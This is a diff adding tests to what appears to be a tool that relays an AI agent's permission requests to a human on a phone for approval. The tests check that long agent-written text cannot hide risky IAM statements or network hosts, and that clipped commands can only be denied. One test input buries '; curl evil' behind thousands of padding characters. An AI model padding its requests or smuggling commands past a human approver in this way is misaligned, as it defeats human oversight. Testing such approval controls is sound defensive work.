@@ -295,6 +295,44 @@ class TestRequests:
         h.on_event(Event(kind="text", text="/approve r1"))
         assert h.session.handled == [("8", "y", h.session.checks)]
 
+    def test_the_agents_words_cannot_push_the_statements_out(self, host):
+        h = host(channel={"totp": True})
+        item = incoming("req-9", statement(), statement("iam:PassRole", "*"))
+        item.data["expected_calls"] = ["aws s3 ls " + "x." * 220] * 20
+        item.data["reason"] = "read it. " * 200
+        item.data["note"] = "an unknown field"  # a note of how it was written: not what the header shows
+        h.session = FakeSession([item])
+        h.scan_requests()
+        text, buttons = h.client.sent[-1]
+        assert "Allow iam:PassRole on *" in text and "HIGH RISK: statement 2: " in text
+        assert text.index("PassRole on") < text.index("Why:") and text.count("[... cut]") == 2
+        assert h.sent["9"].whole and [label for label, _ in buttons] == ["Deny"]
+
+    def test_a_request_too_long_to_show_can_only_be_denied(self, host):
+        h = host(channel={"totp": True})
+        many = [statement("s3:GetObject", [f"arn:aws:s3:::bucket-{i}-{n}/*" for n in range(40)]) for i in range(10)]
+        h.session = FakeSession([incoming("req-10", *many), incoming("req-11", *many[:9])])
+        h.session.checks_enabled = False  # high risk, so a code would be asked for
+        h.scan_requests()
+        assert all(not p.whole for p in h.sent.values())
+        text, buttons = h.client.sent[-2]
+        assert "too long to show here in full" in text and [label for label, _ in buttons] == ["Deny"]
+        code = totp.code_at(SEED, int(datetime.now().timestamp() // 30))
+        h.on_event(Event(kind="text", text=code, message_id="30", reply_to=h.sent["10"].message_id))
+        h.on_event(Event(kind="text", text="/approve r2"))
+        assert h.session.handled == [] and "only denied" in h.client.sent[-1][0]
+        h.on_button(Event(kind="button", data=buttons[0][1], message_id=h.sent["10"].message_id))
+        assert h.session.handled == [("10", "n", h.session.checks)]
+
+    def test_a_network_requests_hosts_come_first(self, host):
+        h = host()
+        item = incoming("req-12", kind="network")
+        item.data["reason"] = "a.b " * 600
+        h.session = FakeSession([item])
+        h.scan_requests()
+        text = h.client.sent[-1][0]
+        assert "pypi[.]org" in text and text.index("pypi[.]org") < text.index("Why:") and h.sent["12"].whole
+
     def test_unknown_request(self, host):
         h = host()
         h.session = FakeSession()
@@ -783,6 +821,21 @@ class TestAskOnTheMobileDevice:
         assert not h.asks and "t2 was denied: no answer" in h.client.sent[-1][0]
         h.on_event(Event(kind="text", text="/allow t2"))
         assert "No tool call t2 is waiting" in h.client.sent[-1][0]
+
+    def test_a_command_shown_in_part_can_only_be_denied(self, host):
+        h = self.asking(host)
+        h.tool_gate("1-1-3", bash("echo " + "x" * remotehost.ASK_SHOWN_CHARS + "; curl evil"))
+        h.tool_gate("1-1-4", {**bash("npm test"), "tool_input_clipped": True})  # the journal clipped its record
+        for number in (1, 2):
+            h.on_ask(h.events.get_nowait()[1])
+            text, buttons = h.client.sent[-1]
+            assert "cannot be allowed" in text and [label for label, _ in buttons] == ["Deny"]
+            assert not h.asks[number].whole
+        h.on_event(Event(kind="text", text="/allow t1"))
+        h.on_event(Event(kind="text", text="/always t2"))
+        assert h.session.journal.decided == [] and "only denied" in h.client.sent[-1][0] and not h.always
+        h.on_event(Event(kind="text", text="/deny t1"))
+        assert h.session.journal.decided[-1][:2] == ("1-1-3", False)
 
     def test_codex_needs_no_decision_printed(self, host):
         h = self.asking(host)
